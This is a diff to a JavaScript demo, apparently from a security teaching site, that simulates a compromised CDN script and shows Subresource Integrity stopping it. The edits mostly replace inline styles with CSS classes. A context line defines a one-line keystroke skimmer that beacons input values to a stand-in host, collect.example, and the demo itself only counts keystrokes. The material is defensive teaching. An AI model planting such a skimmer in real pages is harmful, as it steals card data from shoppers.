@@ -1,8 +1,5 @@
 import { wireToggleDemo } from './_demo-utils.js';
 
-const OK = 'var(--casebook-ok)';
-const BAD = 'var(--casebook-critical)';
-const BTN = 'min-height:40px;padding:6px 12px;border-radius:6px;font:inherit;font-size:13px;cursor:pointer;background:var(--casebook-bg);color:var(--casebook-ink);border:1px solid var(--casebook-border);';
 const URL_ = 'https://cdn.pay.example/widget@3.2.1.js';
 const ORIGINAL = '/* pay-widget 3.2.1 */\nwindow.PayWidget = { mount(el) { el.dataset.ready = "1"; } };\n';
 const SKIMMER = 'document.addEventListener("input", (e) => navigator.sendBeacon("https://collect.example", e.target.value));\n';
@@ -17,7 +14,7 @@ async function setup(vp, mode) {
       <input type="checkbox" data-hacked style="width:20px;height:20px;"> The CDN has been compromised
     </label>
     <pre style="margin:6px 0 0;padding:8px 10px;border:1px solid var(--casebook-border);border-radius:8px;font-size:12px;overflow:auto;"><code>&lt;script src="${URL_}"${mode === 'fixed' ? `\n  integrity="${pinned.slice(0, 22)}…"\n  crossorigin="anonymous"` : ''}&gt;&lt;/script&gt;</code></pre>
-    <button type="button" data-load style="${BTN}font-weight:600;margin-top:8px;">Load checkout</button>
+    <button class="dk-btn dk-mt-8" type="button" data-load>Load checkout</button>
     <div data-checkout style="margin-top:10px;"></div>
     <div data-out role="status" style="margin-top:8px;font-size:13px;line-height:1.6;color:var(--casebook-ink);word-break:break-word;"></div>`;
 
@@ -33,10 +30,10 @@ async function setup(vp, mode) {
     let sent = 0;
     const report = () => {
       $('[data-out]').innerHTML = blocked
-        ? `Served file hashes to <code>${got.slice(0, 22)}…</code>, not the pinned <code>${pinned.slice(0, 22)}…</code>. <strong style="color:${OK};">The browser refuses to run it</strong>, and the page falls back.`
+        ? `Served file hashes to <code>${got.slice(0, 22)}…</code>, not the pinned <code>${pinned.slice(0, 22)}…</code>. <strong class="dk-ok">The browser refuses to run it</strong>, and the page falls back.`
         : skimming
-          ? `The script ran. <strong style="color:${BAD};">Keystrokes sent to collect.example: ${sent}</strong>. Type in the card field. (Nothing leaves this page.)`
-          : `Served file matches <code>${got.slice(0, 22)}…</code>. <strong style="color:${OK};">Widget ran normally.</strong>`;
+          ? `The script ran. <strong class="dk-bad">Keystrokes sent to collect.example: ${sent}</strong>. Type in the card field. (Nothing leaves this page.)`
+          : `Served file matches <code>${got.slice(0, 22)}…</code>. <strong class="dk-ok">Widget ran normally.</strong>`;
     };
     $('[data-card]')?.addEventListener('input', () => { if (skimming) { sent += 1; report(); } });
     report();
